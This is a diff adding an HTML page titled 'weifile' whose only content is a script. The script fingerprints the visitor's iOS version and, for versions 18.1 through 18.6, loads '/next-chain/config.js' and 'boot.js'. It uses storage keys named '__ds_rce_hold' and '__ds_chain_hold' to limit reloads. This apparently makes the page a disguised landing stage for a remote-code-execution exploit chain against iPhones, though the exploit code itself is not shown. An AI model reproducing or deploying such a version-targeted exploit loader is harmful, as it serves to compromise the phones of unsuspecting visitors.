@@ -1,0 +1,102 @@
+<html>
+<head>
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+<meta http-equiv="Pragma" content="no-cache" />
+<meta http-equiv="Expires" content="0" />
+<title>weifile</title>
+</head>
+<body>
+<script type="text/javascript">
+(function () {
+  var DS_BASE = '/next-chain';
+  var HOLD_MS = 10 * 60 * 1000;
+  var HOLD_KEYS = ['__ds_rce_hold', '__ds_chain_hold', '__er_frame_at'];
+
+  function parseIosVersion() {
+    var ua = navigator.userAgent || '';
+    var m = /iPhone OS ([0-9_]+)/.exec(ua);
+    if (!m) m = /CPU (?:iPhone )?OS ([0-9_]+)/.exec(ua);
+    if (!m) m = /CPU OS ([0-9_]+)/.exec(ua);
+    if (!m) {
+      m = /Version\/(\d+)\.(\d+)/.exec(ua);
+      return m ? [parseInt(m[1], 10), parseInt(m[2], 10)] : null;
+    }
+    return m[1].split('_').map(function (p) {
+      return parseInt(p, 10);
+    });
+  }
+
+  function cmpVer(a, b) {
+    for (var i = 0; i < 3; i++) {
+      var ai = (a && a[i]) || 0;
+      var bi = (b && b[i]) || 0;
+      if (ai < bi) return -1;
+      if (ai > bi) return 1;
+    }
+    return 0;
+  }
+
+  function loadScript(src, onload, attempt) {
+    attempt = attempt || 0;
+    var s = document.createElement('script');
+    s.async = false;
+    s.src = src + (src.indexOf('?') >= 0 ? '&' : '?') + '_=' + Date.now();
+    s.onload = function () { if (onload) onload(); };
+    s.onerror = function () {
+      if (attempt < 3) setTimeout(function () { loadScript(src, onload, attempt + 1); }, 200 * (attempt + 1));
+    };
+    (document.body || document.documentElement).appendChild(s);
+  }
+
+  function holdFresh() {
+    var now = Date.now();
+    for (var i = 0; i < HOLD_KEYS.length; i++) {
+      var key = HOLD_KEYS[i];
+      try {
+        var ls = parseInt(localStorage.getItem(key) || '0', 10) || 0;
+        if (ls && now - ls <= HOLD_MS) return true;
+      } catch (e0) {}
+      try {
+        var ss = parseInt(sessionStorage.getItem(key) || '0', 10) || 0;
+        if (ss && now - ss <= HOLD_MS) return true;
+      } catch (e1) {}
+    }
+    return false;
+  }
+
+  function markHold() {
+    var ts = String(Date.now());
+    try {
+      localStorage.setItem('__ds_rce_hold', ts);
+      localStorage.setItem('__ds_chain_hold', ts);
+    } catch (e2) {}
+    try {
+      sessionStorage.setItem('__ds_rce_hold', ts);
+      sessionStorage.setItem('__ds_chain_hold', ts);
+    } catch (e3) {}
+  }
+
+  function loadDs() {
+    if (holdFresh()) return;
+    markHold();
+    var origin = '';
+    try {
+      if (location.origin && location.origin !== 'null') origin = String(location.origin).replace(/\/$/, '');
+    } catch (e) {}
+    loadScript(origin + DS_BASE + '/config.js', function () {
+      loadScript(origin + DS_BASE + '/boot.js');
+    });
+  }
+
+  var ios = parseIosVersion();
+  if (!ios || cmpVer(ios, [18, 1]) < 0) {
+    loadScript('index.js');
+    return;
+  }
+  if (cmpVer(ios, [18, 7]) < 0) {
+    loadDs();
+  }
+})();
+</script>
+</body>
+</html>
